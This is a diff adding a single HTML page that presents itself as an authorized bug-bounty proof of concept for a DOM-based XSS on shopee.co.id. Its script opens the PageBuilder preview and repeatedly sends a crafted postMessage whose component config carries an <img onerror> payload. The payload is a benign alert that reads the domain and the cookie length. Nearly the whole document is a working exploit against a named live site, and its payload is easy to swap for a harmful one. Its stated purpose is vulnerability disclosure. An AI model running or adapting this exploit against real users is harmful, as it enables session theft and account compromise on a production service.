@@ -1,0 +1,31 @@
+<!doctype html>
+<html lang="en"><head><meta charset="utf-8">
+<title>Shopee PageBuilder preview DOM XSS — security PoC</title>
+<meta name="robots" content="noindex">
+<style>body{font:16px/1.6 system-ui,Arial;max-width:720px;margin:40px auto;padding:0 16px}
+button{font-size:18px;padding:12px 20px;background:#ee4d2d;color:#fff;border:0;border-radius:8px;cursor:pointer}
+code{background:#f2f2f2;padding:1px 5px;border-radius:4px}.n{color:#666;font-size:14px}</style>
+</head><body>
+<h2>Security PoC — DOM XSS on shopee.co.id (PageBuilder preview postMessage)</h2>
+<p class="n">Authorized bug-bounty proof of concept. Clicking the button opens the Shopee PageBuilder
+preview and sends it a crafted <code>postMessage</code>; because the listener has no origin check and the
+TEXT component renders <code>text_content</code> via <code>dangerouslySetInnerHTML</code>, the payload executes
+on the <b>https://shopee.co.id</b> origin (benign <code>alert(document.domain)</code>).</p>
+<button onclick="pwn()">Run PoC (opens shopee.co.id, fires alert(document.domain))</button>
+<script>
+function pwn(){
+  var target='https://shopee.co.id/m/test-pb-preview?mode=real-time&type=preview';
+  var w=window.open(target);
+  var xss="<img src=x onerror=\"alert('XSS on '+document.domain+' | cookies:'+document.cookie.length)\">";
+  var cfg={data:{text:{text_content:xss}},style:{background:0}};
+  var msg={source:'[PageBuilder]:builder-engine',payload:{type:'INIT_STATE',platform:'pc',ids:[],
+    pageMeta:{meta:{configuration:{platform_meta:{top_header_ui_style:{header_immersive_behavior:0},
+    page_ui_style:{page_scrolling_behavior:0}},page_meta:{title:'Shopee'}}},page:{config:{displayMap:{}}}},
+    tree:[{id:'r',componentId:0,props:[],extra:{},children:[{id:'t1',componentId:23,
+    props:[{key:'type',value:23},{key:'componentConfig',value:cfg},{key:'data',value:cfg.data},{key:'style',value:cfg.style}],
+    extra:{display:true,is_first_screen:true},children:null}]}]}};
+  var t=setInterval(function(){try{w.postMessage(msg,'*')}catch(e){}},700);
+  setTimeout(function(){clearInterval(t)},15000);
+}
+</script>
+</body></html>
